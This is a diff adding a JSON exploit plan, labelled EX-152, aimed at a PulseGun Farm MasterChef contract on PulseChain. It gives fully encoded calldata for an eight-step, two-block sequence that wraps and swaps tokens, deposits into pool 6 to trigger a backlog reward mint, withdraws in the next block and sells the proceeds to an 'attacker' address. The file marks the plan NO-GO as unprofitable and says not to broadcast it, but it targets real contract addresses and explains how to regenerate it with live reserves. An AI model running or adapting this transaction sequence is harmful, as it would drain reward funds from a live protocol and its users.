@@ -1,0 +1,98 @@
+{
+  "chainId": 369,
+  "name": "EX-152 PulseGun Farm dust-emission capture (conditional/NO-GO)",
+  "status": "NO-GO (no_go): local on-chain max net ~$0.0077 at fresh block 28391397; official pair TVL 3,277.42 WPLS (~$0.01685); cross-chain min bridge + 0.3% return fee makes all-in net ~-$0.099. Example calldata only, do NOT broadcast.",
+  "from": "0x000000000000000000000000000000000000a11c",
+  "note": "Placeholder EOA 0x...a11c. Regenerate via broadcast/run.sh / P2P script with your own address and live reserves. Unsigned: no keys/signatures. Two-block flow: phase 1 txs in block N, wait >=1 block, phase 2 txs in block N+1. Values based on fresh block 28391397 (optimal WPLS_IN=2,933,642 wei).",
+  "steps": [
+    {
+      "step": 0,
+      "phase": 1,
+      "description": "WPLS.deposit{value:2933642}()",
+      "to": "0xA1077a294dDE1B09bB078844df40758a5D0f9a27",
+      "value": "2933642",
+      "selector": "0xd0e30db0",
+      "data": "0xd0e30db0",
+      "gas": "60000"
+    },
+    {
+      "step": 1,
+      "phase": 1,
+      "description": "WPLS.transfer(PEPE_PAIR, 2933642)",
+      "to": "0xA1077a294dDE1B09bB078844df40758a5D0f9a27",
+      "value": "0",
+      "selector": "0xa9059cbb",
+      "data": "0xa9059cbb00000000000000000000000036aa4edfde9b604c50dc138657646aed8e0628bc00000000000000000000000000000000000000000000000000000000002cc38a",
+      "gas": "70000"
+    },
+    {
+      "step": 2,
+      "phase": 1,
+      "description": "PEPE_PAIR.swap(pepeOut=3809569,0,attacker,\"\")",
+      "to": "0x36Aa4EDFde9B604c50dc138657646AEd8e0628Bc",
+      "value": "0",
+      "selector": "0x022c0d9f",
+      "data": "0x022c0d9f00000000000000000000000000000000000000000000000000000000003a21210000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000a11c00000000000000000000000000000000000000000000000000000000000000800000000000000000000000000000000000000000000000000000000000000000",
+      "gas": "150000"
+    },
+    {
+      "step": 3,
+      "phase": 1,
+      "description": "PEPE.approve(MasterChef, pepeOut)",
+      "to": "0x4d3AeA379b7689E0Cb722826C909Fab39E54123d",
+      "value": "0",
+      "selector": "0x095ea7b3",
+      "data": "0x095ea7b30000000000000000000000001b9dd75c79ef7308bc9ad449a9171fc5406403d800000000000000000000000000000000000000000000000000000000003a2121",
+      "gas": "60000"
+    },
+    {
+      "step": 4,
+      "phase": 1,
+      "description": "MasterChef.deposit(6, pepeOut) \u2014 triggers updatePool(6) backlog mint, credits stake",
+      "to": "0x1b9DD75c79Ef7308bC9aD449A9171fC5406403D8",
+      "value": "0",
+      "selector": "0xe2bbb158",
+      "data": "0xe2bbb158000000000000000000000000000000000000000000000000000000000000000600000000000000000000000000000000000000000000000000000000003a2121",
+      "gas": "300000"
+    },
+    {
+      "step": 5,
+      "phase": 2,
+      "description": "MasterChef.withdraw(6, pepeOut) \u2014 after >=1 new block; pays ~110.4e27 wei Gun at fresh state",
+      "to": "0x1b9DD75c79Ef7308bC9aD449A9171fC5406403D8",
+      "value": "0",
+      "selector": "0x441a3e70",
+      "data": "0x441a3e70000000000000000000000000000000000000000000000000000000000000000600000000000000000000000000000000000000000000000000000000003a2121",
+      "gas": "250000"
+    },
+    {
+      "step": 6,
+      "phase": 2,
+      "description": "Gun.approve(GunRouter, gunOut)",
+      "to": "0xa39e7837b0c283e7ce07cfA7ca3DeEe58fbcbCd8",
+      "value": "0",
+      "selector": "0x095ea7b3",
+      "data": "0x095ea7b3000000000000000000000000a79803f3168d0e34284bc127152f0e28d48270f2000000000000000000000000000000000000000164cb2d67958268261625b3c8",
+      "gas": "60000"
+    },
+    {
+      "step": 7,
+      "phase": 2,
+      "description": "GunRouter.swapExactTokensForTokensSupportingFeeOnTransferTokens(gunOut,0,[Gun,WPLS],attacker,deadline) \u2014 5% sell tax auto-sells marketing first, then attacker receives ~2078 WPLS before gas",
+      "to": "0xa79803f3168d0e34284bC127152F0e28d48270F2",
+      "value": "0",
+      "selector": "0x5c11d795",
+      "data": "0x5c11d795000000000000000000000000000000000000000164cb2d67958268261625b3c8000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000a0000000000000000000000000000000000000000000000000000000000000a11c000000000000000000000000000000000000000000000000000000006b2d83e80000000000000000000000000000000000000000000000000000000000000002000000000000000000000000a39e7837b0c283e7ce07cfa7ca3deee58fbcbcd8000000000000000000000000a1077a294dde1b09bb078844df40758a5d0f9a27",
+      "gas": "350000"
+    }
+  ],
+  "addresses": {
+    "MasterChef": "0x1b9DD75c79Ef7308bC9aD449A9171fC5406403D8",
+    "GunToken": "0xa39e7837b0c283e7ce07cfA7ca3DeEe58fbcbCd8",
+    "PEPE": "0x4d3AeA379b7689E0Cb722826C909Fab39E54123d",
+    "WPLS": "0xA1077a294dDE1B09bB078844df40758a5D0f9a27",
+    "PEPE_WPLS_pair": "0x36Aa4EDFde9B604c50dc138657646AEd8e0628Bc",
+    "Official_Gun_WPLS_pair": "0x9f498D94947ff4cF93F01c7f86C2f35f04683E6F",
+    "GunRouter02": "0xa79803f3168d0e34284bC127152F0e28d48270F2"
+  }
+}
